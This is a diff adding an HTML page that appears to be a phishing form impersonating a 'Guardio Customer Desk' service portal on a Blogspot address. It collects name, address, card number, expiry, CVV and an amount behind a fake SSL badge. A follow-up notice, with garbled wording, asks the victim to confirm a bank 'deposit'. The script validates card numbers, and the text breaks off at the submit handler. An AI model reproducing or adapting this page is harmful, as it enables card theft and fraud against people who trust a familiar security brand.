@@ -1,0 +1,743 @@
+<!DOCTYPE html>
+<style>
+#navbar-iframe{
+display:none !important;
+}
+</style>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Customer Desk</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            10%, 30%, 50%, 70%, 90% { transform: translateX(-4px); }
+            20%, 40%, 60%, 80% { transform: translateX(4px); }
+        }
+        .shake { animation: shake 0.4s ease-in-out; }
+
+        @keyframes errorPulse {
+            0% { box-shadow: 0 0 0 0 rgba(239, 68, 68, 0.4); }
+            70% { box-shadow: 0 0 0 8px rgba(239, 68, 68, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(239, 68, 68, 0); }
+        }
+        .error-pulse { animation: errorPulse 0.6s ease-out; }
+
+        @keyframes slideDown {
+            from { opacity: 0; transform: translateY(-8px); max-height: 0; }
+            to { opacity: 1; transform: translateY(0); max-height: 60px; }
+        }
+        .error-slide { animation: slideDown 0.3s ease-out forwards; }
+
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        .fade-in-up { animation: fadeInUp 0.5s ease-out forwards; }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        .spin { animation: spin 1s linear infinite; }
+
+        @keyframes checkmark {
+            0% { stroke-dashoffset: 100; }
+            100% { stroke-dashoffset: 0; }
+        }
+        .checkmark-path {
+            stroke-dasharray: 100;
+            stroke-dashoffset: 100;
+            animation: checkmark 0.6s ease-out 0.3s forwards;
+        }
+
+        @keyframes glowPulse {
+            0%, 100% { box-shadow: 0 0 5px rgba(37, 99, 235, 0.3); }
+            50% { box-shadow: 0 0 20px rgba(37, 99, 235, 0.6); }
+        }
+        .glow-pulse { animation: glowPulse 2s ease-in-out infinite; }
+
+        .checkbox-custom:checked + div {
+            background-color: #2563eb;
+            border-color: #2563eb;
+        }
+        .checkbox-custom:checked + div svg {
+            display: block;
+        }
+
+        /* White and Blue Gradient Background */
+        body {
+            background: linear-gradient(135deg, #ffffff 0%, #eff6ff 30%, #dbeafe 60%, #bfdbfe 100%);
+            min-height: 100vh;
+        }
+
+        /* Mobile input fix - prevent zoom */
+        input, select, textarea {
+            font-size: 16px !important;
+            touch-action: manipulation;
+        }
+
+        /* White glass card with blue accents */
+        .glass-card {
+            background: rgba(255, 255, 255, 0.85);
+            backdrop-filter: blur(20px);
+            border: 1px solid rgba(37, 99, 235, 0.15);
+            box-shadow: 0 25px 50px -12px rgba(37, 99, 235, 0.15);
+        }
+
+        .glass-input {
+            background: rgba(255, 255, 255, 0.9);
+            border: 1px solid rgba(37, 99, 235, 0.2);
+            color: #1e3a5f;
+        }
+
+        .glass-input::placeholder {
+            color: rgba(30, 58, 95, 0.4);
+        }
+
+        .glass-input:focus {
+            background: rgba(255, 255, 255, 1);
+            border-color: rgba(37, 99, 235, 0.5);
+            box-shadow: 0 0 0 3px rgba(37, 99, 235, 0.1);
+        }
+
+        .glass-section {
+            background: rgba(239, 246, 255, 0.6);
+            border: 1px solid rgba(37, 99, 235, 0.1);
+        }
+
+        /* Exp date specific fix */
+        .exp-input {
+            min-width: 0;
+            letter-spacing: 0.05em;
+        }
+
+        ::-webkit-scrollbar { width: 6px; }
+        ::-webkit-scrollbar-track { background: #eff6ff; }
+        ::-webkit-scrollbar-thumb { background: #2563eb; border-radius: 3px; }
+    </style>
+<base target="_blank">
+<link rel="me" href="https://www.blogger.com/profile/17911847452882459823" />
+<meta name='google-adsense-platform-account' content='ca-host-pub-1556223355139109'/>
+<meta name='google-adsense-platform-domain' content='blogspot.com'/>
+<!-- --><style type="text/css">@import url(//www.blogger.com/static/v1/v-css/navbar/3334278262-classic.css);
+div.b-mobile {display:none;}
+</style>
+
+</head>
+<body class="flex items-center justify-center p-3 sm:p-4"><script type="text/javascript">
+    function setAttributeOnload(object, attribute, val) {
+      if(window.addEventListener) {
+        window.addEventListener('load',
+          function(){ object[attribute] = val; }, false);
+      } else {
+        window.attachEvent('onload', function(){ object[attribute] = val; });
+      }
+    }
+  </script>
+<div id="navbar-iframe-container"></div>
+<script type="text/javascript" src="https://apis.google.com/js/platform.js"></script>
+<script type="text/javascript">
+      gapi.load("gapi.iframes:gapi.iframes.style.bubble", function() {
+        if (gapi.iframes && gapi.iframes.getContext) {
+          gapi.iframes.getContext().openChild({
+              url: 'https://www.blogger.com/navbar/1243033418156610965?origin\x3dhttps://customerrequestservices.blogspot.com',
+              where: document.getElementById("navbar-iframe-container"),
+              id: "navbar-iframe"
+          });
+        }
+      });
+    </script>
+
+    <!-- FORM VIEW -->
+    <div id="formView" class="w-full max-w-md glass-card rounded-3xl shadow-2xl overflow-hidden">
+
+        <!-- Header -->
+        <div class="bg-gradient-to-r from-[#1e3a5f] via-[#2563eb] to-[#1e40af] p-6 sm:p-8 text-center relative overflow-hidden">
+            <div class="absolute inset-0 opacity-5" style="background-image: radial-gradient(circle at 2px 2px, white 1px, transparent 0); background-size: 24px 24px;"></div>
+            <div class="relative z-10">
+                <!-- Shield Logo -->
+                <div class="mx-auto mb-3 w-12 h-12 bg-white/10 rounded-xl flex items-center justify-center border border-white/20">
+                    <svg width="24" height="24" viewBox="0 0 100 100" fill="none" xmlns="http://www.w3.org/2000/svg">
+                        <path d="M50 5 L90 20 C90 55 75 85 50 95 C25 85 10 55 10 20 L50 5Z" stroke="white" stroke-width="6" fill="none"/>
+                        <path d="M35 45 L45 55 L65 35" stroke="white" stroke-width="6" stroke-linecap="round" stroke-linejoin="round" fill="none"/>
+                    </svg>
+                </div>
+                <h1 class="text-white text-xl sm:text-2xl font-black tracking-[0.2em] uppercase" style="font-family: 'Arial Black', 'Helvetica Neue', sans-serif;">
+                    Guardio Customer<span class="font-light tracking-[0.15em]">Desk</span>
+                </h1>
+                <div class="w-16 h-0.5 bg-white/20 mt-2 mb-1 rounded-full mx-auto"></div>
+                <p class="text-white/50 text-xs font-medium tracking-[0.15em] uppercase">Service Request Portal</p>
+            </div>
+        </div>
+
+        <form id="customerForm" class="p-5 sm:p-8 space-y-4">
+
+            <!-- Customer Name -->
+            <div class="relative group" id="nameGroup">
+                <label class="block text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em] mb-2 ml-1">Customer Name</label>
+                <div class="relative">
+                    <input type="text" id="customerName" name="customerName" placeholder="Enter customer name" required
+                           class="w-full glass-input rounded-xl px-4 py-3.5 pl-11 text-base
+                                  focus:outline-none transition-all duration-300 hover:border-blue-400/40"/>
+                    <svg class="absolute left-3.5 top-3.5 h-5 w-5 text-[#1e3a5f]/30 group-focus-within:text-blue-500 transition-colors" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M15.75 6a3.75 3.75 0 11-7.5 0 3.75 3.75 0 017.5 0zM4.501 20.118a7.5 7.5 0 0114.998 0A17.933 17.933 0 0112 21.75c-2.676 0-5.216-.584-7.499-1.632z"/>
+                    </svg>
+                </div>
+                <div id="nameError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                    <svg class="h-3.5 w-3.5 flex-shrink-0" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v3.75m9-.75a9 9 0 11-18 0 9 9 0 0118 0zm-9 3.75h.008v.008H12v-.008z"/>
+                    </svg>
+                    <span class="font-medium">Please enter customer name</span>
+                </div>
+            </div>
+
+            <!-- Address -->
+            <div class="relative group" id="addressGroup">
+                <label class="block text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em] mb-2 ml-1">Address</label>
+                <div class="relative">
+                    <input type="text" id="address" name="address" placeholder="Street address" required
+                           class="w-full glass-input rounded-xl px-4 py-3.5 pl-11 text-base
+                                  focus:outline-none transition-all duration-300 hover:border-blue-400/40"/>
+                    <svg class="absolute left-3.5 top-3.5 h-5 w-5 text-[#1e3a5f]/30 group-focus-within:text-blue-500 transition-colors" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M15 10.5a3 3 0 11-6 0 3 3 0 016 0z"/>
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M19.5 10.5c0 7.142-7.5 11.25-7.5 11.25S4.5 17.642 4.5 10.5a7.5 7.5 0 1115 0z"/>
+                    </svg>
+                </div>
+                <div id="addressError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                    <svg class="h-3.5 w-3.5 flex-shrink-0" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v3.75m9-.75a9 9 0 11-18 0 9 9 0 0118 0zm-9 3.75h.008v.008H12v-.008z"/>
+                    </svg>
+                    <span class="font-medium">Please enter address</span>
+                </div>
+            </div>
+
+            <!-- City, State, Zipcode Row -->
+            <div class="grid grid-cols-3 gap-2 sm:gap-3">
+                <div class="relative group" id="cityGroup">
+                    <label class="block text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em] mb-2 ml-1">City</label>
+                    <input type="text" id="city" name="city" placeholder="City" required
+                           class="w-full glass-input rounded-xl px-3 py-3.5 text-base
+                                  focus:outline-none transition-all duration-300 hover:border-blue-400/40"/>
+                    <div id="cityError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                        <span class="font-medium">Required</span>
+                    </div>
+                </div>
+
+                <div class="relative group" id="stateGroup">
+                    <label class="block text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em] mb-2 ml-1">State</label>
+                    <input type="text" id="state" name="state" placeholder="State" required
+                           class="w-full glass-input rounded-xl px-3 py-3.5 text-base
+                                  focus:outline-none transition-all duration-300 hover:border-blue-400/40"/>
+                    <div id="stateError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                        <span class="font-medium">Required</span>
+                    </div>
+                </div>
+
+                <div class="relative group" id="zipGroup">
+                    <label class="block text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em] mb-2 ml-1">Zip</label>
+                    <input type="text" id="zipcode" name="zipcode" placeholder="Zip" maxlength="10" required inputmode="numeric"
+                           class="w-full glass-input rounded-xl px-3 py-3.5 text-base font-mono
+                                  focus:outline-none transition-all duration-300 hover:border-blue-400/40"/>
+                    <div id="zipError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                        <span class="font-medium">Required</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Purpose Checkboxes -->
+            <div class="glass-section rounded-2xl p-4 sm:p-5">
+                <div class="flex items-center gap-2 mb-4">
+                    <svg class="h-4 w-4 text-blue-600" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12h3.75M9 15h3.75M9 18h3.75m3 .75H18a2.25 2.25 0 002.25-2.25V6.108c0-1.135-.845-2.098-1.976-2.192a48.424 48.424 0 00-1.123-.08m-5.801 0c-.065.21-.1.433-.1.664 0 .414.336.75.75.75h4.5a.75.75 0 00.75-.75 2.25 2.25 0 00-.1-.664m-5.8 0A2.251 2.251 0 0113.5 2.25H15c1.012 0 1.867.668 2.15 1.586m-5.8 0c-.376.023-.75.05-1.124.08C9.095 4.01 8.25 4.973 8.25 6.108V8.25m0 0H4.875c-.621 0-1.125.504-1.125 1.125v11.25c0 .621.504 1.125 1.125 1.125h9.75c.621 0 1.125-.504 1.125-1.125V9.375c0-.621-.504-1.125-1.125-1.125H8.25zM6.75 12h.008v.008H6.75V12zm0 3h.008v.008H6.75V15zm0 3h.008v.008H6.75V18z"/>
+                    </svg>
+                    <span class="text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em]">Purpose</span>
+                </div>
+
+                <div class="flex gap-4 sm:gap-6">
+                    <label class="flex items-center gap-3 cursor-pointer group">
+                        <input type="checkbox" id="purposeChange" name="purpose" value="Change" class="checkbox-custom hidden">
+                        <div class="w-6 h-6 border-2 border-blue-200 rounded-lg flex items-center justify-center transition-all duration-200 group-hover:border-blue-400">
+                            <svg class="w-4 h-4 text-white hidden" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7"/>
+                            </svg>
+                        </div>
+                        <span class="text-[#1e3a5f] text-sm font-medium">Change</span>
+                    </label>
+
+                    <label class="flex items-center gap-3 cursor-pointer group">
+                        <input type="checkbox" id="purposeCancel" name="purpose" value="Cancel" class="checkbox-custom hidden">
+                        <div class="w-6 h-6 border-2 border-blue-200 rounded-lg flex items-center justify-center transition-all duration-200 group-hover:border-blue-400">
+                            <svg class="w-4 h-4 text-white hidden" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7"/>
+                            </svg>
+                        </div>
+                        <span class="text-[#1e3a5f] text-sm font-medium">Cancel</span>
+                    </label>
+
+                    <label class="flex items-center gap-3 cursor-pointer group">
+                        <input type="checkbox" id="purposeActive" name="purpose" value="Active" class="checkbox-custom hidden">
+                        <div class="w-6 h-6 border-2 border-blue-200 rounded-lg flex items-center justify-center transition-all duration-200 group-hover:border-blue-400">
+                            <svg class="w-4 h-4 text-white hidden" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="3" d="M5 13l4 4L19 7"/>
+                            </svg>
+                        </div>
+                        <span class="text-[#1e3a5f] text-sm font-medium">Active</span>
+                    </label>
+                </div>
+                <div id="purposeError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                    <svg class="h-3.5 w-3.5 flex-shrink-0" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v3.75m9-.75a9 9 0 11-18 0 9 9 0 0118 0zm-9 3.75h.008v.008H12v-.008z"/>
+                    </svg>
+                    <span class="font-medium">Please select at least one purpose</span>
+                </div>
+            </div>
+
+            <!-- Payment Method Section -->
+            <div class="glass-section rounded-2xl p-4 sm:p-5">
+                <div class="flex items-center gap-2 mb-4">
+                    <svg class="h-4 w-4 text-blue-600" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.25 8.25h19.5M2.25 9h19.5m-16.5 5.25h6m-6 2.25h3m-3.75 3h15a2.25 2.25 0 002.25-2.25V6.75A2.25 2.25 0 0019.5 4.5h-15a2.25 2.25 0 00-2.25 2.25v10.5A2.25 2.25 0 004.5 19.5z"/>
+                    </svg>
+                    <span class="text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em]">Payment Method</span>
+                </div>
+
+                <div class="space-y-4">
+                    <!-- Card Number -->
+                    <div class="relative group" id="cardGroup">
+                        <label class="block text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em] mb-2 ml-1">Card Number</label>
+                        <div class="relative">
+                            <input type="text" id="cardNumber" name="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19" required inputmode="numeric"
+                                   class="w-full glass-input rounded-xl px-4 py-3.5 pl-11 text-base font-mono tracking-wider
+                                          focus:outline-none transition-all duration-300 hover:border-blue-400/40"/>
+                            <svg class="absolute left-3.5 top-3.5 h-5 w-5 text-[#1e3a5f]/30 group-focus-within:text-blue-500 transition-colors" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M2.25 8.25h19.5M2.25 9h19.5m-16.5 5.25h6m-6 2.25h3m-3.75 3h15a2.25 2.25 0 002.25-2.25V6.75A2.25 2.25 0 0019.5 4.5h-15a2.25 2.25 0 00-2.25 2.25v10.5A2.25 2.25 0 004.5 19.5z"/>
+                            </svg>
+                        </div>
+                        <div id="cardError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                            <svg class="h-3.5 w-3.5 flex-shrink-0" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v3.75m9-.75a9 9 0 11-18 0 9 9 0 0118 0zm-9 3.75h.008v.008H12v-.008z"/>
+                            </svg>
+                            <span class="font-medium">Invalid card number</span>
+                        </div>
+                    </div>
+
+                    <!-- Exp Date & CVV Row -->
+                    <div class="grid grid-cols-2 gap-3">
+                        <!-- Exp Date -->
+                        <div class="relative group" id="expiryGroup">
+                            <label class="block text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em] mb-2 ml-1">Exp Date</label>
+                            <div class="relative">
+                                <input type="text" id="expiry" name="expiry" placeholder="MM/YY" maxlength="5" required inputmode="numeric"
+                                       class="w-full glass-input exp-input rounded-xl px-4 py-3.5 pl-10 text-base font-mono text-center
+                                              focus:outline-none transition-all duration-300 hover:border-blue-400/40"/>
+                                <svg class="absolute left-3 top-3.5 h-5 w-5 text-[#1e3a5f]/30 group-focus-within:text-blue-500 transition-colors" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M6.75 3v2.25M17.25 3v2.25M3 18.75V7.5a2.25 2.25 0 012.25-2.25h13.5A2.25 2.25 0 0121 7.5v11.25m-18 0A2.25 2.25 0 005.25 21h13.5A2.25 2.25 0 0021 18.75m-18 0v-7.5A2.25 2.25 0 015.25 9h13.5A2.25 2.25 0 0121 11.25v7.5"/>
+                                </svg>
+                            </div>
+                            <div id="expiryError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                                <span class="font-medium">Invalid</span>
+                            </div>
+                        </div>
+
+                        <!-- CVV -->
+                        <div class="relative group" id="cvvGroup">
+                            <label class="block text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em] mb-2 ml-1">CVV</label>
+                            <div class="relative">
+                                <input type="tel" id="cvv" name="cvv" placeholder="•••" maxlength="4" required inputmode="numeric"
+                                       class="w-full glass-input rounded-xl px-4 py-3.5 pl-10 text-base font-mono tracking-widest text-center
+                                              focus:outline-none transition-all duration-300 hover:border-blue-400/40"/>
+                                <svg class="absolute left-3 top-3.5 h-5 w-5 text-[#1e3a5f]/30 group-focus-within:text-blue-500 transition-colors" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M16.5 10.5V6.75a4.5 4.5 0 10-9 0v3.75m-.75 11.25h10.5a2.25 2.25 0 002.25-2.25v-6.75a2.25 2.25 0 00-2.25-2.25H6.75a2.25 2.25 0 00-2.25 2.25v6.75a2.25 2.25 0 002.25 2.25z"/>
+                                </svg>
+                            </div>
+                            <div id="cvvError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                                <span class="font-medium">Invalid</span>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Amount - Full Width Below -->
+                    <div class="relative group" id="amountGroup">
+                        <label class="block text-[11px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em] mb-2 ml-1">Amount</label>
+                        <div class="relative">
+                            <input type="text" id="amount" name="amount" placeholder="0.00" required inputmode="decimal"
+                                   class="w-full glass-input rounded-xl px-4 py-3.5 pl-10 text-base font-mono
+                                          focus:outline-none transition-all duration-300 hover:border-blue-400/40"/>
+                            <span class="absolute left-3.5 top-3.5 text-[#1e3a5f]/40 text-sm font-mono">$</span>
+                        </div>
+                        <div id="amountError" class="hidden mt-2 flex items-center gap-1.5 text-red-500 text-xs error-slide">
+                            <span class="font-medium">Required</span>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Security Badge -->
+            <div class="flex items-center justify-center gap-3 py-2">
+                <div class="flex items-center gap-1.5 bg-emerald-50 border border-emerald-200 rounded-full px-3 py-1.5">
+                    <svg class="h-3.5 w-3.5 text-emerald-600" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5" d="M9 12.75L11.25 15 15 9.75m-3-7.036A11.959 11.959 0 013.598 6 11.99 11.99 0 003 9.749c0 5.592 3.824 10.29 9 11.623 5.176-1.332 9-6.03 9-11.622 0-1.31-.21-2.571-.598-3.751h-.152c-3.196 0-6.1-1.248-8.25-3.285z"/>
+                    </svg>
+                    <span class="text-[10px] text-emerald-700 font-bold uppercase tracking-wider">256-bit SSL Secure</span>
+                </div>
+            </div>
+
+            <!-- Submit Button -->
+            <button type="submit" id="submitBtn" class="w-full group relative overflow-hidden rounded-2xl bg-gradient-to-r from-[#1e3a5f] via-[#2563eb] to-[#1e40af] p-px shadow-lg shadow-blue-500/20 hover:shadow-blue-500/40 transition-all duration-500 hover:scale-[1.02] active:scale-[0.98]">
+                <div class="relative bg-gradient-to-r from-[#1e3a5f] via-[#2563eb] to-[#1e40af] rounded-[15px] px-6 py-4 overflow-hidden">
+                    <div class="absolute inset-0 bg-gradient-to-r from-transparent via-white/10 to-transparent -translate-x-full group-hover:translate-x-full transition-transform duration-1000"></div>
+                    <span id="btnText" class="relative flex items-center justify-center gap-3 text-white font-black text-lg tracking-widest uppercase">
+                        <span>Submit</span>
+                        <svg class="h-5 w-5 transition-transform duration-300 group-hover:translate-x-2" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5" d="M13.5 4.5L21 12m0 0l-7.5 7.5M21 12H3"/>
+                        </svg>
+                    </span>
+                    <span id="btnLoader" class="hidden relative flex items-center justify-center gap-3 text-white font-black text-lg tracking-widest uppercase">
+                        <svg class="h-5 w-5 spin" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5" d="M16.023 9.348h4.992v-.001M2.985 19.644v-4.992m0 0h4.992m-4.993 0l3.181 3.183a8.25 8.25 0 0013.803-3.7M4.031 9.865a8.25 8.25 0 0113.803-3.7l3.181 3.182"/>
+                        </svg>
+                        <span>Processing...</span>
+                    </span>
+                </div>
+            </button>
+
+            <div class="text-center space-y-2 pt-2">
+                <p class="text-[10px] text-[#1e3a5f]/50">
+                    By submitting, you agree to our <span class="text-blue-600 cursor-pointer hover:underline font-medium">Terms</span> and <span class="text-blue-600 cursor-pointer hover:underline font-medium">Privacy Policy</span>
+                </p>
+                <p class="text-[9px] text-[#1e3a5f]/40 uppercase tracking-widest">© 2026 Customer Desk Inc. All rights reserved.</p>
+            </div>
+        </form>
+    </div>
+
+    <!-- SUCCESS VIEW -->
+    <div id="successView" class="hidden w-full max-w-md glass-card rounded-3xl shadow-2xl overflow-hidden fade-in-up">
+
+        <div class="bg-gradient-to-r from-[#1e3a5f] via-[#2563eb] to-[#1e40af] p-6 sm:p-8 text-center relative overflow-hidden">
+            <div class="absolute inset-0 opacity-5" style="background-image: radial-gradient(circle at 2px 2px, white 1px, transparent 0); background-size: 24px 24px;"></div>
+            <div class="relative z-10">
+                <div class="mx-auto mb-4 w-16 h-16 bg-white/10 rounded-full flex items-center justify-center border border-white/20">
+                    <svg class="w-8 h-8 text-white" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path class="checkmark-path" stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5" d="M5 13l4 4L19 7"/>
+                    </svg>
+                </div>
+                <h1 class="text-white text-xl font-black tracking-[0.2em] uppercase" style="font-family: 'Arial Black', 'Helvetica Neue', sans-serif;">
+                    Customer<span class="font-light tracking-[0.15em]">Desk</span>
+                </h1>
+                <p class="text-white/50 text-xs font-medium tracking-widest uppercase mt-2">Submission Confirmed</p>
+            </div>
+        </div>
+
+        <div class="p-5 sm:p-8 space-y-5">
+            <div class="text-center space-y-3">
+                <h2 class="text-[#1e3a5f] text-lg font-bold tracking-wide">Thank You, <span id="displayCustomerName" class="text-blue-600">Customer</span>!</h2>
+                <p class="text-[#1e3a5f]/60 text-sm leading-relaxed">
+                    Your request has been submitted successfully. Our team will process it and get back to you shortly.
+                </p>
+                <div class="w-12 h-0.5 bg-blue-400/30 mx-auto rounded-full"></div>
+            </div>
+
+            <!-- Card Info Box -->
+            <div class="glass-section rounded-2xl p-5 sm:p-6 glow-pulse">
+                <div class="flex items-center gap-2 mb-4">
+                    <svg class="h-4 w-4 text-blue-600" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M2.25 8.25h19.5M2.25 9h19.5m-16.5 5.25h6m-6 2.25h3m-3.75 3h15a2.25 2.25 0 002.25-2.25V6.75A2.25 2.25 0 0019.5 4.5h-15a2.25 2.25 0 00-2.25 2.25v10.5A2.25 2.25 0 004.5 19.5z"/>
+                    </svg>
+                    <span class="text-[10px] font-bold text-[#1e3a5f]/60 uppercase tracking-[0.15em]">Card Verification</span>
+                </div>
+
+                <p class="text-[#1e3a5f]/60 text-xs leading-relaxed mb-4">
+                    Card ending in <span id="displayLastFour" class="text-[#1e3a5f] font-mono font-bold">•••• 0000</span> has been verified.
+                </p>
+
+                <div class="glass-input rounded-xl p-4">
+                    <div class="flex items-start gap-3">
+                        <svg class="h-5 w-5 text-amber-500 mt-0.5 flex-shrink-0" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="1.5" d="M12 9v3.75m-9.303 3.376c-.866 1.5.217 3.374 1.948 3.374h14.71c1.73 0 2.813-1.874 1.948-3.374L13.949 3.378c-.866-1.5-3.032-1.5-3.898 0L2.697 16.126zM12 15.75h.007v.008H12v-.008z"/>
+                        </svg>
+                        <div>
+                            <p class="text-[#1e3a5f] text-xs font-semibold mb-1">Important Notice</p>
+                            <p class="text-[#1e3a5f]/60 text-xs leading-relaxed">
+                                Please check your bank account and confirm the small deposit before we proceed with your request. This helps us verify your card ownership and prevent Refund Your Money.
+                            </p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <button onclick="location.reload()" class="w-full bg-gradient-to-r from-[#1e3a5f] via-[#2563eb] to-[#1e40af] text-white font-bold py-4 rounded-xl tracking-wider uppercase text-sm hover:shadow-lg hover:shadow-blue-500/30 transition-all duration-300 hover:scale-[1.02] active:scale-[0.98]">
+                Submit Another Request
+            </button>
+
+            <div class="text-center pt-2">
+                <p class="text-[9px] text-[#1e3a5f]/40 uppercase tracking-widest">© 2026 Customer Desk Inc. All rights reserved.</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Card number formatting
+        document.getElementById('cardNumber').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\s/g, '').replace(/[^0-9]/g, '');
+            let formattedValue = '';
+            for (let i = 0; i < value.length; i++) {
+                if (i > 0 && i % 4 === 0) formattedValue += ' ';
+                formattedValue += value[i];
+            }
+            e.target.value = formattedValue;
+        });
+
+        // Expiry formatting
+        document.getElementById('expiry').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\//g, '').replace(/[^0-9]/g, '');
+            if (value.length >= 2) {
+                value = value.substring(0, 2) + '/' + value.substring(2, 4);
+            }
+            e.target.value = value;
+        });
+
+        // CVV - numbers only
+        document.getElementById('cvv').addEventListener('input', function(e) {
+            e.target.value = e.target.value.replace(/[^0-9]/g, '');
+        });
+
+        // Amount formatting
+        document.getElementById('amount').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/[^0-9.]/g, '');
+            const parts = value.split('.');
+            if (parts.length > 2) {
+                value = parts[0] + '.' + parts[1];
+            }
+            if (parts[1] && parts[1].length > 2) {
+                value = parts[0] + '.' + parts[1].substring(0, 2);
+            }
+            e.target.value = value;
+        });
+
+        // Zipcode - numbers only
+        document.getElementById('zipcode').addEventListener('input', function(e) {
+            e.target.value = e.target.value.replace(/[^0-9-]/g, '');
+        });
+
+        // Validation functions
+        function showError(fieldId, errorId, show = true) {
+            const field = document.getElementById(fieldId);
+            const error = document.getElementById(errorId);
+            if (show) {
+                error.classList.remove('hidden');
+                field.classList.add('border-red-400/50', 'shake', 'error-pulse');
+                field.classList.remove('border-blue-200');
+                setTimeout(() => field.classList.remove('shake', 'error-pulse'), 600);
+            } else {
+                error.classList.add('hidden');
+                field.classList.remove('border-red-400/50');
+                field.classList.add('border-blue-200');
+            }
+        }
+
+        function validateCardNumber(cardNumber) {
+            const clean = cardNumber.replace(/\s/g, '');
+            if (!/^\d{13,19}$/.test(clean)) return false;
+            let sum = 0;
+            let isEven = false;
+            for (let i = clean.length - 1; i >= 0; i--) {
+                let digit = parseInt(clean.charAt(i), 10);
+                if (isEven) {
+                    digit *= 2;
+                    if (digit > 9) digit -= 9;
+                }
+                sum += digit;
+                isEven = !isEven;
+            }
+            return sum % 10 === 0;
+        }
+
+        function validateExpiry(expiry) {
+            if (!/^\d{2}\/\d{2}$/.test(expiry)) return false;
+            const [month, year] = expiry.split('/').map(Number);
+            if (month < 1 || month > 12) return false;
+            const now = new Date();
+            const currentYear = now.getFullYear() % 100;
+            const currentMonth = now.getMonth() + 1;
+            if (year < currentYear || (year === currentYear && month < currentMonth)) return false;
+            return true;
+        }
+
+        function validateCVV(cvv) {
+            return /^\d{3,4}$/.test(cvv);
+        }
+
+        // Form submission
+        document.getElementById('customerForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            let isValid = true;
+
+            // Customer Name
